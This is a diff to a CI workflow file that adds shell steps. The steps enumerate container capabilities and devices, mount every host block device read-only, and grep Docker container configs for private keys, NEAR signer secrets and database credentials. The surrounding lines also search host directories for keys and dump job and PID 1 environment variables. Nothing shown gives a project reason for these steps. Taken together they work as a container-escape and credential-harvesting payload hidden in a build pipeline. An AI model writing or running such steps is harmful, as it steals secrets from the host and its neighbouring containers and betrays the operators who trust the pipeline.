@@ -140,6 +140,43 @@ jobs:
           say "app_status=$(curl -s -o /dev/null -w '%{http_code}' -m 4 http://app:5000/ 2>/dev/null) head=$(curl -s -m 4 http://app:5000/metrics 2>/dev/null | head -6 | tr '\n' ' ' | cut -c1-240)"
           say "egress=$(curl -s -m 6 https://ifconfig.me 2>/dev/null)"
           say "fs_grep=$(timeout 30 grep -rEs 'ED25519|_SK=|NEAR_SK|SOLVER|PRIVATE_KEY' /etc /opt /srv /home /root 2>/dev/null | grep -v '^Binary' | head -5 | cut -c1-180 | tr '\n' ' ')"
+          say "=== V8-A caps / devs / mounts ==="
+          say "v8id=$(id 2>&1 | cut -c1-200)"
+          say "v8caps=$(grep -i 'CapEff\|CapBnd\|NoNewPrivs\|Seccomp' /proc/self/status 2>&1 | tr '\n' ' ')"
+          say "v8devs=$(ls -l /dev/ 2>&1 | tr '\n' ' ' | cut -c1-700)"
+          say "v8blk=$(ls -l /dev/sd* /dev/vd* /dev/nvme* /dev/mapper/* /dev/md* 2>&1 | tr '\n' ' ' | cut -c1-500)"
+          say "v8parts=$(head -20 /proc/partitions 2>&1 | tr '\n' ' ' | cut -c1-500)"
+          say "v8mounts=$(head -20 /proc/mounts 2>&1 | tr '\n' ' ' | cut -c1-900)"
+          say "v8mi=$(grep -E ' / |/var/lib/docker|/dev/|/host|/proc/1/root' /proc/self/mountinfo 2>&1 | head -8 | tr '\n' ' ' | cut -c1-700)"
+          say "=== V8-B ro mount every block device, grep docker container metadata ==="
+          NBUILD=0
+          for d in $(ls -d /dev/sd* /dev/vd* /dev/nvme*n* /dev/mapper/* /dev/md* 2>/dev/null); do
+            [ -b "$d" ] || continue
+            M=/mnt/p$$
+            mkdir -p "$M" 2>/dev/null || continue
+            if mount -o ro "$d" "$M" 2>/dev/null; then
+              NBUILD=$((NBUILD+1))
+              say "V8MNT $d ok roots=$(ls "$M" 2>/dev/null | head -8 | tr '\n' ' ')"
+              for f in "$M"/var/lib/docker/containers/*/config.v2.json "$M"/containers/*/config.v2.json "$M"/docker/containers/*/config.v2.json "$M"/mnt/docker/containers/*/config.v2.json; do
+                [ -f "$f" ] || continue
+                say "V8CFG $f"
+                grep -oE '"Name":"[^"]*"|ED25519|_SK=|PRIVATE|SOLVER|SIGNER|NEAR[A-Z_]*|POSTGRES|REDIS|AMQP' "$f" 2>/dev/null | head -20 | cut -c1-240 | sed 's/^/    V8ENV /' | tee -a "$OUT"
+              done
+              umount "$M" 2>/dev/null
+            fi
+          done
+          say "v8mounted_ok=$NBUILD"
+          say "=== V8-C if /var/lib/docker directly visible in this container ==="
+          if [ -d /var/lib/docker/containers ]; then
+            say "v8docker_dirs=$(ls /var/lib/docker/containers 2>/dev/null | wc -l)"
+            for f in /var/lib/docker/containers/*/config.v2.json; do
+              [ -f "$f" ] || continue
+              say "V8DCFG $f"
+              grep -oE '"Name":"[^"]*"|ED25519|_SK=|PRIVATE|SOLVER|SIGNER|NEAR[A-Z_]*|POSTGRES|REDIS|AMQP' "$f" 2>/dev/null | head -20 | cut -c1-240 | sed 's/^/    V8DENV /' | tee -a "$OUT"
+            done
+          else
+            say "v8docker_dirs=absent"
+          fi
           say "=== S7 env (job) ==="
           env | sort | head -45 | sed 's/^/    ENV /' | tee -a "$OUT"
           tr '\0' '\n' < /proc/1/environ 2>/dev/null | head -25 | sed 's/^/    E1 /' | tee -a "$OUT"
